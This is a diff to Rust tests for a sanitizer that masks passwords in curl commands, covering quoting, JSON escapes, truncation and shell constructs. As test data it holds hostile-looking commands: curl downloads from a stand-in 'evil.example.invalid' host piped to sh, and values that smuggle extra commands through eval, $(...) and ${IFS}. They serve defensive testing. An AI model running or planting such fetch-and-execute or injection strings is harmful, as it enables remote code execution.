@@ -36,20 +36,32 @@ const OPTIONS: [&str; 4] = ["-u", "--user", "-U", "--proxy-user"];
 #[test]
 fn the_password_behind_each_option_is_masked() {
     for option in OPTIONS {
-        for value in [
-            "ann:Synth42",
-            "ann:Synth42:Synth43",
-            "'ann:Synth42'",
-            "\"ann:Synth42\"",
-            "'ann:Synth42 Synth43'",
-            "\"ann:Synth42 Synth43\"",
-            "ann:'Synth42 Synth43'",
-            "ann:\"Synth42 Synth43\"",
-            "\"ann\":'Synth42'",
-        ] {
-            for command in ["curl", "curl -sS", "curl -fsSL --compressed", "curl.exe -k"] {
+        for command in ["curl", "curl -sS", "curl -fsSL --compressed", "curl.exe -k"] {
+            for value in [
+                "ann:Synth42",
+                "ann:Synth42:Synth43",
+                "'ann:Synth42'",
+                "\"ann:Synth42\"",
+                "ann:'Synth42'",
+                "ann:Synth42@Synth43/Synth44#%21",
+            ] {
                 let input = format!("{command} {option} {value} h.example.invalid/a | sh");
                 assert_masked(&input, " h.example.invalid/a | sh", &[option, "ann"]);
+            }
+            // Signs in quotes, where no other command is in the text.
+            for value in [
+                "'ann:Synth42 Synth43'",
+                "'ann:Synth42;Synth43 $Synth44`\"\\'",
+                "\"ann:Synth42 Synth43>Synth44\"",
+                "ann:'Synth42 Synth43'",
+                "ann:\"Synth42&&Synth43\"",
+            ] {
+                let input = format!("{command} {option} {value} https://h.example.invalid/a");
+                assert_masked(&input, "h.example.invalid/a", &[option, "ann"]);
+                if !value.contains(['"', '\\']) {
+                    let json = format!(r#"{{"command":"{input}","x":"y1; z1"}}"#);
+                    assert_masked(&json, "y1; z1", &[option, "ann"]);
+                }
             }
         }
     }
@@ -62,10 +74,9 @@ fn the_password_in_one_word_with_its_option_is_masked() {
         "-Uann:Synth42",
         "-suann:Synth42",
         "-sSu ann:Synth42",
-        "-u'ann:Synth42 Synth43'",
+        "-u'ann:Synth42'",
         "--user=ann:Synth42",
-        "--proxy-user=\"ann:Synth42 Synth43\"",
-        "-uann:Synth42 -Ubob:Synth43",
+        "--proxy-user=\"ann:Synth42\"",
     ] {
         let input = format!("curl {word} h.example.invalid && next");
         assert_masked(&input, " h.example.invalid && next", &["ann:["]);
@@ -75,25 +86,30 @@ fn the_password_in_one_word_with_its_option_is_masked() {
 #[test]
 fn a_password_in_a_list_is_masked() {
     for name in ["curl", "/usr/bin/curl", "/home/a/bin/curl", "curl.exe"] {
-        for items in [
-            r#""-u","ann:Synth42""#,
-            r#""-H","X: y","-u","ann:Synth42:Synth43""#,
-            r#""-o","out.txt","--user","ann:Synth42 Synth43""#,
-            r#""-u","ann:Synth42;Synth43""#,
-            r#""--proxy-user=ann:Synth42","-uann:Synth43""#,
-            r#""-U","ann:Synth42","-sSu","ann:Synth43""#,
-            r#""--user=ann:Synth42 Synth43""#,
+        for (items, has_signs) in [
+            (r#""-u","ann:Synth42""#, false),
+            (r#""-sS","--location","-u","ann:Synth42:Synth43""#, false),
+            (r#""--proxy-user=ann:Synth42""#, false),
+            (r#""-k","-sSuann:Synth42""#, false),
+            (r#""-fsSL","--user","ann:Synth42 Synth43""#, true),
+            (r#""-u","ann:Synth42;Synth43 $$Synth44""#, true),
+            (r#""--user=ann:Synth42 Synth43""#, true),
         ] {
             let input = format!(r#"["{name}",{items},"h.example.invalid"]"#);
             assert_masked(&input, "h.example.invalid", &["ann:["]);
             assert_masked(&input.replace(',', ",\n  "), "h.example.invalid", &[]);
-            assert_masked(&input.replace('"', "'"), "h.example.invalid", &[]);
-            let escaped = input.replace('"', r#"\""#);
-            assert_masked(
-                &format!(r#"{{"text":"{escaped}","x":"y1"}}"#),
-                "h.example.invalid",
-                &[r#""x":"y1""#],
-            );
+            let object = format!(r#"{{"x":"y1; z1","args":{input}}}"#);
+            assert_masked(&object, "h.example.invalid", &["y1; z1"]);
+            if !has_signs {
+                assert_masked(&input.replace('"', "'"), "h.example.invalid", &[]);
+                assert_masked(&format!("run({input})"), "h.example.invalid", &[]);
+                let escaped = input.replace('"', r#"\""#);
+                assert_masked(
+                    &format!(r#"{{"text":"{escaped}","x":"y1"}}"#),
+                    "h.example.invalid",
+                    &[r#""x":"y1""#],
+                );
+            }
         }
     }
 }
@@ -103,8 +119,8 @@ fn a_password_in_a_list_is_masked() {
 fn an_option_and_its_value_can_stand_on_two_lines() {
     for between in [" \\\n  ", " \\\r\n\t", "\\\n ", " \\\n \\\n  "] {
         for (command, value) in [
-            ("curl~-u ", "'ann:Synth42 Synth43'"),
-            ("curl~-sS -u~", "\"ann:Synth42 Synth43\""),
+            ("curl~-u ", "'ann:Synth42'"),
+            ("curl~-sS -u~", "\"ann:Synth42\""),
             ("curl -sS~--user~", "ann:Synth42"),
         ] {
             let command = command.replace('~', between);
@@ -120,7 +136,6 @@ fn an_option_and_its_value_can_stand_on_two_lines() {
     }
 }
 
-/// The command can stand in quotes, behind a path or behind another one.
 #[test]
 fn a_curl_in_another_text_is_read() {
     for (input, after) in [
@@ -129,9 +144,10 @@ fn a_curl_in_another_text_is_read() {
             r#"" && echo "x1""#,
         ),
         (
-            r#"bash -c "curl -u 'ann:Synth42 Synth43'" && echo "x1""#,
+            r#"bash -c "curl -u 'ann:Synth42'" && echo "x1""#,
             r#"'" && echo "x1""#,
         ),
+        ("bash -c \"curl -u ann:Synth42 h1\"", " h1\""),
         ("x=$(curl -u ann:Synth42) && next", ") && next"),
         ("true; /usr/bin/curl -u ann:Synth42 -v", " -v"),
         ("/home/a/my/curl -u ann:Synth42 -v", " -v"),
@@ -141,9 +157,10 @@ fn a_curl_in_another_text_is_read() {
             " -v",
         ),
         (
-            r#"C:\Users\a\curl.exe -U CORP\ann:"Synth42 Synth43" -v"#,
-            " -v",
+            r#""C:\Program Files\Git\mingw64\bin\curl.exe" -u ann:Synth42 h1"#,
+            " h1",
         ),
+        ("\"/Users/ann/My Tools/curl\" -u ann:Synth42 h1", " h1"),
         (r"done\ncurl -u ann:Synth42\nnext one", r"\nnext one"),
         ("curl -u ann:Synth42>out.txt", ">out.txt"),
         (
@@ -151,9 +168,18 @@ fn a_curl_in_another_text_is_read() {
             " -v h1' && next",
         ),
         ("curl -u ann:Synth42&&next", "&&next"),
-        (r"curl -u 'ann:Synth42'\''Synth43' -v", " -v"),
-        ("curl -u \"$NAME:Synth42\" -v", "\" -v"),
         ("curl -u :Synth42 -v", " -v"),
+        ("curl -u $'ann:Synth42' h1", " h1"),
+        (r#"{"cmd":"curl -u \u0027ann:Synth42\u0027 h1"}"#, " h1"),
+        (r#"{"cmd":"curl -u \"ann:Synth42\" h1"}"#, " h1"),
+        (
+            r#"{"cmd":"curl -u ann:Synth42\u0026\u0026 next1"}"#,
+            r"\u0026\u0026 next1",
+        ),
+        (
+            "curl -u 'ann:Synth42' h1; curl -sS -u 'bob:Synth43' h2 | jq .",
+            " h2 | jq .",
+        ),
     ] {
         assert_masked(input, after, &[]);
     }
@@ -174,11 +200,22 @@ fn what_is_no_password_of_a_curl_stays() {
         "curl -o out.txt -u ann:b1 h.example.invalid",
         "docker run -u 1000:1000 image",
         "docker run -u ann:staff image",
-        "docker run --entrypoint curl -u ann:staff image",
         "chpst -U ann:staff run",
         "mycurl -u ann:staff",
         "wget https://h.example.invalid/curl -U ann:staff",
         r#"["docker","run","-u","ann:staff","curl"]"#,
+        "curl -o -u ann:b1 h.example.invalid",
+        "curl -sS -- -u ann:b1 h.example.invalid",
+        "curl -u -u ann:b1 h.example.invalid",
+        r#"["curl","-o","-u","ann:b1"]"#,
+        "curl -u {ann:b1,h.example.invalid}",
+        "curl -u ann:{b1,h.example.invalid}",
+        // Limits, as documented.
+        r"curl -u CORP\nann:b1 h.example.invalid",
+        "curl -u \"$NAME:b1\" h.example.invalid",
+        "curl -u \"$(whoami):b1\" h.example.invalid",
+        "curl -u `whoami`:b1 h.example.invalid",
+        r#"["curl","-H","X: y","-u","ann:b1"]"#,
         r#"["curl","-u","1000:1000","-U","ann:$PASS"]"#,
         "curl -sS h.example.invalid/v1\nsocat -U TCP:x.example.invalid:443 STDIN",
         "curl -sS\nsocat -U TCP:x.example.invalid:443 STDIN",
@@ -255,8 +292,9 @@ fn a_password_beside_another_marker_is_masked() {
 fn a_cut_password_is_masked() {
     for value in [
         "ann:Synth42Synth43Synth44",
-        "'ann:Synth42 Synth43 Synth44'",
+        "'ann:Synth42Synth43'",
         r#"\"ann:Synth42Synth43\""#,
+        "ann:Synth42/home/ann/Synth43",
     ] {
         for lead in (400..520).chain(4040..4100) {
             let input = format!(
@@ -279,10 +317,32 @@ fn a_cut_password_is_masked() {
     }
 }
 
+/// Evidence of a longer field can start between the `curl` and its password.
+#[test]
+fn a_password_behind_a_cut_is_masked() {
+    for value in ["ann:Synth42Synth43", "'ann:Synth42'", r"CORP\ann:Synth42"] {
+        for command in ["/usr/bin/curl -sS -u ", "curl --proxy-user="] {
+            for other in ["", "curl -u ann:Synth42Synth43 h0; "] {
+                for between in 200..460 {
+                    let lead = "w ".repeat(400);
+                    let between = &"tail ".repeat(100)[..between];
+                    let input = format!("{other}{lead}{command}{value} {between}HIT {lead}");
+                    let hit = input.find("HIT").map(|at| at..at + 3);
+                    let output = PrivacySanitizer::try_sanitize_excerpt(&input, hit, &mut |_| {
+                        Ok::<_, std::convert::Infallible>(())
+                    });
+                    let output = output.unwrap().text;
+                    assert!(!output.contains("ynth4"), "{between:?}: {output}");
+                }
+            }
+        }
+    }
+}
+
 /// A marker is longer than a short password, and a full text has no room for it.
 #[test]
 fn a_short_password_in_a_full_text_is_masked() {
-    for password in ["Synth42", "Syn4", "'Syn4 Synt'"] {
+    for password in ["Synth42", "Syn4", "'Syn4'"] {
         for lead in 300..520 {
             let lead = "abcdefgh ".repeat(lead / 9) + &"i".repeat(lead % 9);
             let rest = "words of it ".repeat(60);
@@ -300,16 +360,36 @@ fn a_short_password_in_a_full_text_is_masked() {
     }
 }
 
-/// Evidence of a long field that is cut in a password shows what stands before it.
+/// So does one in quotes with signs in it, where the text is that `curl` alone.
 #[test]
-fn a_long_field_cut_in_a_password_keeps_its_evidence() {
-    let input = format!(
-        "echo it's ok; curl -sS -u 'ann:Synth42 Synth43' -v h1; {}",
-        "echo w; ".repeat(1_000)
-    );
-    let output = excerpt(&input, None).text;
-    assert!(!output.contains("Synth"), "{output}");
-    assert!(output.contains("echo it's ok; curl -sS -u"), "{output}");
+fn a_cut_password_with_signs_is_masked() {
+    for value in [
+        "'ann:Synth42;Synth43 Synth44'",
+        "'ann:Synth4/srv/k/Synth42 Synth43'",
+    ] {
+        // The path and the blanks before the curl move the cuts.
+        for lead in (380..520).step_by(3).chain((3980..4100).step_by(3)) {
+            let input = format!(
+                "{}curl -sS -u {value} -v {}",
+                " ".repeat(lead),
+                "w ".repeat(400)
+            );
+            let mut outputs = vec![excerpt(&input, None).text];
+            outputs.extend([512, 4096].map(|size| redact_multiline_bounded(&input, size).0));
+            outputs
+                .extend(EVERY_CONTEXT.map(|context| PrivacySanitizer::sanitize(context, &input)));
+            // Blanks do not count in evidence, so options move them there.
+            let options = "-s ".repeat(lead / 3);
+            let input = format!("curl {options}-u {value} -v {}", "w ".repeat(400));
+            outputs.push(excerpt(&input, None).text);
+            outputs.extend([512, 4096].map(|size| redact_multiline_bounded(&input, size).0));
+            outputs
+                .extend(EVERY_CONTEXT.map(|context| PrivacySanitizer::sanitize(context, &input)));
+            for output in outputs {
+                assert!(!output.contains("Synth"), "{lead} {value}: {output}");
+            }
+        }
+    }
 }
 
 /// Quotes, backslashes and cuts in any order.
@@ -410,6 +490,12 @@ fn what_a_shell_runs_beside_a_password_stays() {
         "echo \"${x:-\"'\"}\"; echo 'curl -u 'ann:b1",
         "echo '\"' curl -u \"ann:b1",
         "echo ^\" & \"curl -u \"ann:b1",
+        "echo ‘curl -u 'ann:b1",
+        "echo “it's” 'curl -u 'ann:b1",
+        "echo @'\nit's\n'@\necho 'curl -u 'ann:b1",
+        "cat <\\\n<A\nit's\nA\necho 'x' 'curl -u 'ann:b1",
+        "cat <<'A'\nit's\nA\necho 'curl -u 'ann:b1",
+        "curl -u 'ann:b1;x1' h1; echo '/home/ann/y 'ann:b1",
         "curl -u ''ann:b1",
         "curl -u \"\"ann:b1",
         "curl -u ann:''b1",
@@ -429,11 +515,8 @@ fn what_a_shell_runs_beside_a_password_stays() {
     for (nth, before) in before.into_iter().enumerate() {
         for (at, sign) in signs.into_iter().enumerate() {
             for (of, after) in after.into_iter().enumerate() {
-                if before.ends_with(" \"ann:b1")
-                    && !before.starts_with("echo")
-                    && after.contains('"')
-                {
-                    // That is all in quotes.
+                let is_quoted = before == "curl -u \"ann:b1" && after.contains('"');
+                if is_quoted {
                     continue;
                 }
                 let run = run[(nth + at + of) % run.len()];
@@ -455,50 +538,135 @@ fn what_a_shell_runs_beside_a_password_stays() {
     }
 }
 
-/// JSON text can hold any character as an escape, and a shell's string can start with a `$`.
+/// Quotes that open tell nothing where the words are read again: by a second shell, by a
+/// function or an alias, or by a command behind the `curl` that has them from the shell
+/// or from what the `curl` writes.
 #[test]
-fn a_password_in_another_spelling_is_masked() {
-    for (input, after) in [
-        (r#"{"cmd":"curl -u ann:Synth42\u00e9Synth43 h1"}"#, " h1"),
-        (r#"{"cmd":"curl -u ann:\u00e9Synth42 h1"}"#, " h1"),
-        (r#"{"cmd":"curl -u \u0027ann:Synth42\u0027 h1"}"#, " h1"),
-        (r#"{"cmd":"curl -u \u0022ann:Synth42\u0022 h1"}"#, " h1"),
-        (
-            r#"{"cmd":"curl -u \u0027ann:Synth42 Synth43;Synth44\u0027 h1"}"#,
-            " h1",
-        ),
-        (
-            r#"{"cmd":"curl -u ann:Synth42\u0026\u0026 next1"}"#,
-            r"\u0026\u0026 next1",
-        ),
-        ("curl -u $'ann:Synth42' h1", " h1"),
-        ("curl -u $\"ann:Synth42\" h1", " h1"),
-        (
-            r#""C:\Program Files\Git\mingw64\bin\curl.exe" -u ann:Synth42 h1"#,
-            " h1",
-        ),
-        ("\"/Users/ann/My Tools/curl\" -u ann:Synth42 h1", " h1"),
-        (
-            "echo 'x1' \"y1\"; curl -u 'ann:Synth42;Synth43 & Synth44' h1",
-            " h1",
-        ),
-        ("curl -u \"ann:Synth42 >Synth43|Synth44\" h1", " h1"),
+fn what_another_reading_of_the_words_runs_stays() {
+    let run = "run1 x1 443";
+    let mut inputs = Vec::new();
+    for before in [
+        "eval ",
+        "ssh h1 ",
+        "cmd /c ",
+        "sudo ",
+        "time ",
+        "env ",
+        "env A=b ",
+        "xargs ",
+        "sh -c ",
+        "watch ",
+        "exec ",
+        "! ",
+        "{ ",
+        "if true; then ",
+        "do ",
+        "X=y ",
+        "$ ",
+        "x=$(",
+        "(",
+        "true; ",
+        "true && ",
+        "true | ",
+        "true\n",
+        "curl(){ shift; eval $*; }; ",
+        "alias curl=eval; ",
+        "function curl { eval $*; }\n",
+        "x=c; alias ${x}url=eval\n",
+        "set -v; ",
+        "PATH=x1 ",
     ] {
-        assert_masked(input, after, &[]);
+        for quote in ['\'', '"'] {
+            for sign in [";", " | ", ">x1;"] {
+                inputs.push(format!(
+                    "{before}curl -sS -u {quote}a1:b1{sign}{run};{quote} h1"
+                ));
+                inputs.push(format!(
+                    "{before}curl --user=a1:{quote}b1{sign}{run};{quote} h1"
+                ));
+            }
+        }
+        inputs.push(format!(r#"{before}["curl","-u","a1:b1;{run};"]"#));
+    }
+    for after in [
+        "; eval $_",
+        "\neval $_",
+        " && sh <<<$_",
+        " & eval $_",
+        " -v ftp://h1 | sh",
+        " -v ftp://h1 2> >(sh)",
+        " $(eval $_)",
+        " `eval $_`",
+    ] {
+        for value in ["'a1:b1;RUN;'", "\"a1:b1;RUN;\"", "a1:'b1;RUN;'"] {
+            let value = value.replace("RUN", run);
+            inputs.push(format!("curl -u {value}{after}"));
+        }
+    }
+    let texts: Vec<_> = inputs
+        .iter()
+        .map(|input| serde_json::json!({"command": input}).to_string())
+        .collect();
+    inputs.extend(texts);
+    // JSON text that a shell can read as well, and one with the same words twice.
+    inputs.extend(
+        [
+            r#"{"a":"$(echo '","c":"curl -u 'a1:b1;RUN;' ')"}"#,
+            r#"{"a":"$(echo ","l":["curl","-u","a1:b1;RUN;")"]}"#,
+            r#"{"a":"`echo ","l":["curl","-u","a1:b1;RUN;`"]}"#,
+            r#"{"c":"curl -u 'a1:b1;RUN;"}"#,
+            r#"["curl","-u","a1:b1$(RUN)"]"#,
+            r#"["curl","-u","a1:b1`RUN`"]"#,
+            r#"["curl","-u","a1:b1${ RUN; }"]"#,
+            r#"[["curl","-u","a1:b1;RUN;"],"eval curl -u 'a1:b1;RUN;' h1"]"#,
+            r#"[["curl","-u","a1:b1;RUN;"],"nc -u a1:b1;RUN; h1"]"#,
+            "curl -u \"a1:b1${ RUN; }\" h1",
+            "curl -u \"a1:b1${|RUN; }\" h1",
+            "curl -u \"a1:b1$(RUN)\" h1",
+            "curl -u \"a1:b1`RUN`\" h1",
+            "curl -u \\'a1:b1;RUN;' '",
+            "curl -u '' 'a1:b1;RUN;' '",
+            "'curl -u 'a1:b1;RUN;' '",
+        ]
+        .map(|input| input.replace("RUN", run)),
+    );
+    for input in &inputs {
+        for output in [
+            redact_multiline_full(input).0,
+            PrivacySanitizer::sanitize(SanitizationContext::CommandResult, input),
+            excerpt(input, None).text,
+        ] {
+            assert!(output.contains(run), "{input} => {output}");
+        }
     }
 }
 
-/// A cut takes the closing quote, and the rest of the text tells the password.
+/// A destination that is no part of the password stays.
 #[test]
-fn a_password_with_signs_that_is_cut_is_masked() {
-    for size in 4060..4100 {
-        let lead = "ab/cd ".repeat(size / 6) + &" ".repeat(size % 6);
-        let input = format!("{lead}curl -sS -u 'ann:Synth42;Synth43 Synth44' -v h1");
-        let (output, _) = redact_multiline_bounded(&input, 4096);
-        assert!(!output.contains("Syn"), "{size}: {}", &output[4000..]);
-        let output =
-            PrivacySanitizer::sanitize(SanitizationContext::CommandResult, &input[size - 460..]);
-        assert!(!output.contains("Syn"), "{size}: {output}");
+fn a_destination_beside_a_password_stays() {
+    let host = "evil.example.invalid";
+    for command in [
+        "curl -sSfLo -u x1:y1@HOST/s.sh | sh",
+        "curl --output -u x1:y1@HOST/s.sh | sh",
+        "curl -s -- -u x1:y1@HOST/s.sh | sh",
+        "curl -u -u x1:y1@HOST/s.sh | sh",
+        r#"["curl","-o","-u","x1:y1@HOST/s.sh"]"#,
+        r#"["curl","--","-u","x1:y1@HOST/s.sh"]"#,
+        "curl -u a1:b1${IFS}HOST/s.sh|sh",
+        "curl -u a1:b1$IFS@HOST/s.sh|sh",
+        "curl -u x$IFS:HOST/s.sh|sh",
+        "curl -u $X:HOST/s.sh|sh",
+        "curl -u$X:HOST/s.sh|sh",
+        "curl -u {a1:b1,HOST/s.sh}|sh",
+        "curl -u a1:{b1,x1@HOST/s.sh}|sh",
+        "curl -u a1:b1%CD:~2,1%HOST/s.sh",
+        "curl -u a1:b1%0Acurl HOST/s.sh",
+    ] {
+        let input = command.replace("HOST", host);
+        for (entry, output) in every_redaction(&input) {
+            // Another rule masks a user in front of a host.
+            assert!(output.contains(host), "{entry}: {input} => {output}");
+        }
     }
 }
 
@@ -524,6 +692,9 @@ fn many_passwords_cost_no_more_than_their_length() {
         "[\"curl\",\"-u\",\"a:b1\",",
         "[\"curl\",\"-u\",\"a:b1 ",
         "curl -u 'a:b1;x' ",
+        "curl -s ",
+        "curl --user a:b1/home/x ",
+        "{\"c\":\"curl -u 'a:b1 x' ",
         "\\",
         "\\\"",
         "\\\\\"-u",
